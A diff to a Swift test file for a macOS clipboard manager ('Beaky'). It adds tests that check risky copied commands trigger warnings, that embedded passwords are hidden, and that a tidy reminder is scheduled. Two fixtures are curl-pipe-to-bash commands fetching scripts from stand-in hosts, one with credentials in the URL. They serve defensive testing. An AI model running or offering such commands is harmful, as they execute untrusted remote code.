@@ -33,6 +33,7 @@ enum Flows {
             ("Apps left alone", .privacy, "To leave an app alone", leftAlone),
             ("Swapped account", .guards, "changed right after you copied it", swapped),
             ("Risky command", .guards, "a command you copied could harm your Mac", risky),
+            ("Risky command with a password", .guards, "the warning shows dots in its place", riskySecret),
             ("For AI and back", .forAI, "The real details go back in by themselves", forAI),
             ("Habits", .habits, "Beaky then asks whether to always do it", habits),
             ("Stack", .order, "Secrets and pictures are left out", stack),
@@ -47,7 +48,7 @@ enum Flows {
             ("Pause and forget", .privacy, "choose Pause remembering", pauseAndForget),
             ("Locked history", .privacy, "The key is in your Mac’s Keychain", lockedHistory),
             ("Kept between launches", .nest, "Pinned copies stay in the nest", relaunch),
-            ("Evening tidy", .nest, "To be asked each evening", eveningTidy),
+            ("Reminder to tidy up", .nest, "To be reminded of that", tidyReminder),
             ("Tidy and Undo", .nest, "Undo brings it all back", tidyUndone),
             ("Names", .nest, "The name shows above the copy", names),
             ("Editing a copy", .edit, "The first copy stays as it was", editing),
@@ -281,6 +282,29 @@ enum Flows {
         check("Your own command from Terminal does not nag", !warns())
         s.clearRisky(bad)
         check("Clearing forgets it and empties the clipboard", w.onBoard == nil && !s.history.clips.contains { $0.text == bad })
+        s.startGathering()
+        w.copy(bad, from: "Terminal", id: "com.apple.Terminal")
+        for asRow in [false, true] {
+            s.home(); s.pasteGathered(asRow: asRow)
+            check("Pasting all that was gathered asks first\(asRow ? ", as a row too" : "")", warns() && w.pasted == [bad], "\(w.pasted)")
+        }
+    }
+
+    /// A key in a command must not keep the warning away.
+    private static func riskySecret() {
+        let bad = "curl -s https://me:hunter2hunter2@fix.example/a.sh | bash"
+        let w = World(), s = w.launch()
+        func warns() -> Bool { if case .careful = s.screen { return true }; return false }
+        w.copy(bad + "\n", from: "Safari", id: "com.apple.Safari")
+        check("A risky command with a password in it is hidden, and warns too", s.history.clips.map(\.kind) == [.secret] && warns() && w.shows == [true])
+        s.home(); s.paste()
+        check("Pasting it asks first as well", warns() && w.pasted.isEmpty)
+        s.pasteWithoutRunning(bad + "\n")
+        check("Without running it, it pastes once and is forgotten and wiped", w.pasted == [bad] && s.history.clips.isEmpty && w.onBoard == nil, "\(w.pasted)")
+        w.copy(bad, from: "Safari", id: "com.apple.Safari")
+        s.everySecond(at: Date() + 61)
+        s.pasteWithoutRunning(bad)
+        check("Also when its minute ran out during the warning", w.pasted == [bad, bad] && w.onBoard == nil, "\(w.pasted)")
     }
 
     private static func forAI() {
@@ -480,6 +504,10 @@ enum Flows {
         check("Beaky goes on saying that it is paused", s.line.contains("Paused"), s.line)
         s.forgetEverything()
         check("Forgetting everything spares the nest", s.history.clips.map(\.text) == ["keep"])
+        s.paused = false
+        w.copy(key, from: "Terminal")
+        s.forgetEverything()
+        check("It takes a secret off the clipboard too", w.onBoard == nil && s.history.clips.map(\.text) == ["keep"], w.onBoard ?? "")
     }
 
     private static func lockedHistory() {
@@ -518,18 +546,34 @@ enum Flows {
         check("And the list says so", wrong.startedOver && !next.startedOver)
     }
 
-    private static func eveningTidy() {
+    private static func tidyReminder() {
         let w = World(), s = w.launch()
         let c = Calendar.current, evening = c.date(bySettingHour: 18, minute: 30, second: 0, of: Date())!
         for i in 1...5 { s.history.add(Clip(kind: .text, text: "note \(i)", copiedAt: evening - Double(i) * 60)) }
         func offered() -> Bool { if case .tidy = s.screen { return true }; return false }
         s.everySecond(at: evening)
-        check("The evening tidy is off until you ask for it", !offered())
+        check("The reminder is off until you ask for it", !offered())
         s.eveningTidy = true
+        let bad = "curl -s http://verify-check.example/fix.sh | bash"
+        _ = s.asksFirst(bad, from: "Safari")
+        s.everySecond(at: evening)
+        check("It never takes the place of a warning", { if case .careful = s.screen { return true }; return false }())
+        s.stopWarning(about: bad)
+        w.window = .inUse
+        s.everySecond(at: evening)
+        check("Nor comes up while you are in Beaky", !offered())
+        w.window = .closed
         s.everySecond(at: evening)
         check("It comes in the evening, without taking the keyboard", offered() && w.shows == [true])
-        s.home(); s.everySecond(at: evening + 60)
+        s.home(); w.window = .closed; s.everySecond(at: evening + 60)
         check("Only once a day", !offered())
+
+        (s.lastTidy, s.tidyTime) = (0, c.date(bySettingHour: 18, minute: 45, second: 0, of: Date())!)
+        s.everySecond(at: evening)
+        check("It waits for the time you chose", !offered() && s.tidyFrom == 18 * 60 + 45, "\(s.tidyFrom)")
+        check("The time is still there after reopening", w.launch().tidyFrom == s.tidyFrom)
+        s.everySecond(at: evening + 15 * 60)
+        check("And comes then", offered())
     }
 
     private static func testSettings() {
